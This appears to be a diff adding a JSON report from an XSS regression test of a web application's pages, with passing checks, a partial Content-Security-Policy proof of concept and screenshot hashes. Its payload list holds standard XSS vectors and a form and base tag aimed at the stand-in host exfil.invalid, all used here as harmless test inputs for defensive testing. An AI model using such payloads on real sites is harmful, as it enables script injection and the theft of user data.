@@ -1,0 +1,151 @@
+{
+  "author": "李斌",
+  "complete": true,
+  "failed": null,
+  "results": [
+    {
+      "name": "R01 production files and source sink inventory",
+      "status": "PASS"
+    },
+    {
+      "name": "R02 positive control detects executable HTML without CSP",
+      "status": "PASS"
+    },
+    {
+      "name": "R03 Studio product/theme inputs and rendered sentence escape payloads",
+      "status": "PASS"
+    },
+    {
+      "name": "R04 P01/P04 stored title body tags images and history survive reload without execution",
+      "status": "PASS"
+    },
+    {
+      "name": "R04b stored versions clipboard TXT and PNG export remain inert",
+      "status": "PASS"
+    },
+    {
+      "name": "R05 P03 stored brand rules words bans and reference text remain literal",
+      "status": "PASS"
+    },
+    {
+      "name": "R05b actual Markdown and pasted reference intake stores text without HTML rendering",
+      "status": "PASS"
+    },
+    {
+      "name": "R06 P02 product category and notes from persistent snapshot remain literal",
+      "status": "PASS"
+    },
+    {
+      "name": "R07 actual CSV import renders and persists HTML-shaped product/category safely",
+      "status": "PASS"
+    },
+    {
+      "name": "R08 actual brand create and cross-tab snapshot event remain literal",
+      "status": "PASS"
+    },
+    {
+      "name": "R09 malformed stored domains fail closed without script execution",
+      "status": "PASS"
+    },
+    {
+      "name": "R10 login URL allowlist rejects JavaScript data and external return destinations",
+      "status": "PASS"
+    },
+    {
+      "name": "R11 demo credentials discarded; storage-tier tamper only enables local fixed Mock",
+      "status": "PASS"
+    },
+    {
+      "name": "R11b stored account profile fields are literal across pages and refresh",
+      "status": "PASS"
+    },
+    {
+      "name": "R12 clean browser profile does not share another profile drafts",
+      "status": "PASS"
+    },
+    {
+      "name": "R13 no payload markup URL execution or business network during input tests",
+      "status": "PASS"
+    },
+    {
+      "name": "R14 meta partial POC enforces base object form and referrer locally",
+      "status": "PASS"
+    },
+    {
+      "name": "R15 partial meta POC intentionally does not fix script execution or HTTP headers",
+      "status": "PASS"
+    },
+    {
+      "name": "R16 seven-page baseline versus partial meta POC visual comparison",
+      "status": "PASS"
+    },
+    {
+      "name": "R17 live Google Fonts load with partial meta POC; no new origins",
+      "status": "PASS"
+    }
+  ],
+  "payloads": [
+    "<img src=\"/S58-missing\" onerror=\"window.__xss58=1\">",
+    "<svg onload=\"window.__xss58=2\"></svg>",
+    "<script>window.__xss58=3</script>",
+    "\"><img src=\"/S58-missing\" onerror=\"window.__xss58=4\">",
+    "javascript:window.__xss58=5",
+    "data:image/svg+xml,<svg xmlns=\"http://www.w3.org/2000/svg\" onload=\"window.__xss58=6\"/>",
+    "[恶意链接](javascript:window.__xss58=7)",
+    "https://exfil.invalid/S58-SYNTHETIC",
+    "<form action=\"https://exfil.invalid/\"><input name=\"S58-SYNTHETIC\"></form>",
+    "<iframe srcdoc=\"<script>parent.__xss58=8</script>\"></iframe>",
+    "{{constructor.constructor(\"window.__xss58=9\")()}}",
+    "<base href=\"https://exfil.invalid/\">"
+  ],
+  "visual": [
+    {
+      "route": "fusion",
+      "changedPixels": 0,
+      "baselineSHA256": "1daa18befa9ac55f21d1037c5cb55110538068e6a1ff0ef38b8085cdd92897ce",
+      "metaSHA256": "1daa18befa9ac55f21d1037c5cb55110538068e6a1ff0ef38b8085cdd92897ce"
+    },
+    {
+      "route": "fusion/studio",
+      "changedPixels": 0,
+      "baselineSHA256": "0276b94b3f3ae24e1da1a902fa0ea0c733de196f21eda7c3a8abf4a9209d1220",
+      "metaSHA256": "0276b94b3f3ae24e1da1a902fa0ea0c733de196f21eda7c3a8abf4a9209d1220"
+    },
+    {
+      "route": "fusion/analytics",
+      "changedPixels": 0,
+      "baselineSHA256": "9fdb3bc165694a80320c4e0510ae74031e604b137bc5c3313589d45e14b80005",
+      "metaSHA256": "9fdb3bc165694a80320c4e0510ae74031e604b137bc5c3313589d45e14b80005"
+    },
+    {
+      "route": "fusion/brand",
+      "changedPixels": 0,
+      "baselineSHA256": "49051704d41a4f23da6eb23e39602e29a0e1d15bd5123cb563fd0b2e671e0273",
+      "metaSHA256": "49051704d41a4f23da6eb23e39602e29a0e1d15bd5123cb563fd0b2e671e0273"
+    },
+    {
+      "route": "fusion/library",
+      "changedPixels": 0,
+      "baselineSHA256": "b1ce1345c8234329fb2362c6a747819caa70693de2fb09d2b9392dc06b48e1ef",
+      "metaSHA256": "b1ce1345c8234329fb2362c6a747819caa70693de2fb09d2b9392dc06b48e1ef"
+    },
+    {
+      "route": "fusion/account",
+      "changedPixels": 0,
+      "baselineSHA256": "3f62cca71deaf9dad5d8ba9b0f3e093dba24dd51b920f34708084bfc1729387f",
+      "metaSHA256": "3f62cca71deaf9dad5d8ba9b0f3e093dba24dd51b920f34708084bfc1729387f"
+    },
+    {
+      "route": "fusion/plans",
+      "changedPixels": 0,
+      "baselineSHA256": "bac3c4b4a0fd7ad0181d878d78c999fd48a4b6c26d226783632e77aba90f1178",
+      "metaSHA256": "bac3c4b4a0fd7ad0181d878d78c999fd48a4b6c26d226783632e77aba90f1178"
+    }
+  ],
+  "pageErrors": [],
+  "onlineFonts": true,
+  "siteDeployment": false,
+  "realProviderCalls": false,
+  "partialMeta": "<meta name=\"referrer\" content=\"no-referrer\"><meta http-equiv=\"Content-Security-Policy\" content=\"base-uri 'none'; object-src 'none'; form-action 'none'\">",
+  "scope": "Loopback static files only, no CSP headers on control; synthetic inputs and browser storage. POC HTML injected in test response only; no product file modified. No real Sites challenge compatibility or full XSS guarantee."
+}
